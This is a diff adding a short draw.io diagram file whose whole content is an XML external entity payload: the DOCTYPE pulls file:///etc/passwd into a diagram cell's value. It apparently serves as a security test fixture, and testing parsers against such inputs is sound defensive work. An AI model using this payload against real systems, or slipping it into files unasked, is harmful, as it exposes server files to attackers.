@@ -1,0 +1,3 @@
+<?xml version="1.0"?>
+<!DOCTYPE mxfile [<!ENTITY secret SYSTEM "file:///etc/passwd">]>
+<mxfile><diagram name="Page-1" id="p"><mxGraphModel><root><mxCell id="0"/><mxCell id="1" parent="0" value="&secret;"/></root></mxGraphModel></diagram></mxfile>
